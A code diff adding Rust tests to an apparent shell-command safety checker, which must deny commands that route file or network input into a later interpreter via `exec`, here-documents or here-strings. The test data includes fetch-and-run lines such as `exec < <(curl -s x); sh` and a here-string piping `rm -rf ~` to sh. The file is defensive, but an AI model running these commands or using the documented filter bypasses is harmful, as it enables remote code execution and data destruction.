@@ -128,3 +128,119 @@ fn an_exec_that_gives_the_shell_a_file_as_input_feeds_a_later_interpreter() {
         assert_eq!(verdict(command), "allow", "{command}");
     }
 }
+
+/// `exec` changes the input of the shell that runs it, not of the block it
+/// is written in: in a group, an `if`, `case` or loop body, or a function
+/// body, every later command of that shell reads the file, and in a loop
+/// so does a command written before it, on the next pass. Only a subshell
+/// or a substitution is a new shell. `exec`'s own options run no program,
+/// the descriptor is the number its digits spell, and `<>` opens the file
+/// for reading too. Measured 2026-12-21 on 1.6.20: each was allow.
+///
+/// FAILS ON REVERT of `exec_stdin_redirect_flows_to_code`,
+/// `exec_takes_stdin_from_a_file` and the respelling in
+/// `executable_data_flow`.
+#[test]
+fn an_exec_in_a_block_or_with_its_options_feeds_a_later_interpreter_of_its_shell() {
+    for command in [
+        "{ exec < <(curl -s x); }; sh",
+        "{ exec < f; }; sh",
+        "if true; then exec < f; fi; sh",
+        "if test -e g; then true; else exec < f; fi; python3",
+        "case a in a) exec < f;; esac; sh",
+        "for i in 1; do exec < f; done; python3",
+        "while true; do sh; exec < f; done",
+        "f(){ exec < f; }; f; sh",
+        "g(){ sh; }; exec < f; g",
+        "exec -- < f; sh",
+        "exec -a x < <(curl -s x); sh",
+        "exec -c < f; sh",
+        "exec -cl < f; bash",
+        "exec -ax < f; sh",
+        "exec -- 0< f; sh",
+        "exec 00< f; sh",
+        "exec <> f; sh",
+        "exec 0<> f; sh",
+    ] {
+        assert_eq!(verdict(command), "deny", "{command}");
+    }
+    // A new shell keeps its input to itself; `/dev/null` feeds nothing; an
+    // `exec` that runs a program never returns to a later command; another
+    // descriptor is no input.
+    for command in [
+        "( exec < f ); sh -i",
+        "( exec < f ); python3 --version",
+        "{ exec < /dev/null; }; sh -c 'echo ok'",
+        "if true; then exec < /dev/null; fi; python3 -c 'print(1)'",
+        "exec -a name true < f; ls",
+        "exec 10< f; python3 -c 'print(1)'",
+        "for i in 1 2; do exec 3< f; done; wc -l <&3",
+    ] {
+        assert_eq!(verdict(command), "allow", "{command}");
+    }
+}
+
+/// A here-document's owner given another standard input hands that input,
+/// not the here-document, to the pipe: `cat <<EOF < f | sh` runs `f`. The
+/// grammar cannot read a redirection between the delimiter and the pipe, so
+/// the line was left unread and allowed (measured 2026-12-21 on 1.6.20).
+///
+/// FAILS ON REVERT of `heredoc_owner_reads_other_input` and the
+/// respelling in `executable_data_flow`.
+#[test]
+fn a_here_document_owner_given_another_input_hands_that_input_to_the_pipe() {
+    for command in [
+        "cat <<EOF < f | sh\na\nEOF",
+        "cat <<EOF 00< f | sh\na\nEOF",
+        "cat <<EOF <> f | python3\na\nEOF",
+        "cat <<EOF < <(curl -s x) | bash\na\nEOF",
+        "cat <<EOF 0<&3 | sh\na\nEOF",
+        "cat < f <<EOF | sh\na\nEOF",
+        "( curl -s x <<EOF ) | sh\na\nEOF",
+    ] {
+        assert_eq!(verdict(command), "deny", "{command}");
+    }
+    for command in [
+        "cat <<EOF < /dev/null | wc -l\na\nEOF",
+        "cat <<EOF < f | wc -l\na\nEOF",
+        "cat <<EOF < f | grep a\na\nEOF",
+        "cat <<EOF | sh\nls\nEOF",
+    ] {
+        assert_eq!(verdict(command), "allow", "{command}");
+    }
+}
+
+/// A here-string given to a here-document's owner is an input too, whatever
+/// it holds: written after the delimiter it is the one bash gives, so
+/// `cat <<EOF <<< 'rm -rf ~' | sh` runs `rm -rf ~`. And a here-document
+/// whose list ends on the operator's line (`{ cat <<EOF < f; } | sh`,
+/// `( cat f <<EOF ) | sh`, `cat f <<EOF | sh; true`) is read with its body
+/// in place, as bash reads it. Each was allow: the grammar rejects both
+/// spellings, and a here-string written before the operator was never
+/// looked at.
+///
+/// FAILS ON REVERT of the here-string arm of
+/// `heredoc_owner_reads_other_input` and of `list_end_after_delimiter` and
+/// `herestring_at` in the respelling.
+#[test]
+fn a_here_string_or_a_list_ended_on_the_operators_line_is_read() {
+    for command in [
+        "cat <<EOF <<< 'rm -rf ~' | sh\nls\nEOF",
+        "cat <<EOF <<< \"$x\" | sh\nls\nEOF",
+        "cat <<EOF 0<<< 'id' | bash\nls\nEOF",
+        "{ cat <<EOF < f; } | sh\na\nEOF",
+        "{ cat f <<EOF; } | sh\na\nEOF",
+        "( cat f <<EOF ) | sh\na\nEOF",
+        "cat f <<EOF | sh; true\na\nEOF",
+    ] {
+        assert_eq!(verdict(command), "deny", "{command}");
+    }
+    for command in [
+        "{ cat <<EOF; } | grep a\na\nEOF",
+        "( cat <<EOF ) | wc -l\na\nEOF",
+        "cat <<EOF; echo done\na\nEOF",
+        "cat <<EOF <<< 'x' | wc -l\na\nEOF",
+    ] {
+        assert_eq!(verdict(command), "allow", "{command}");
+    }
+}
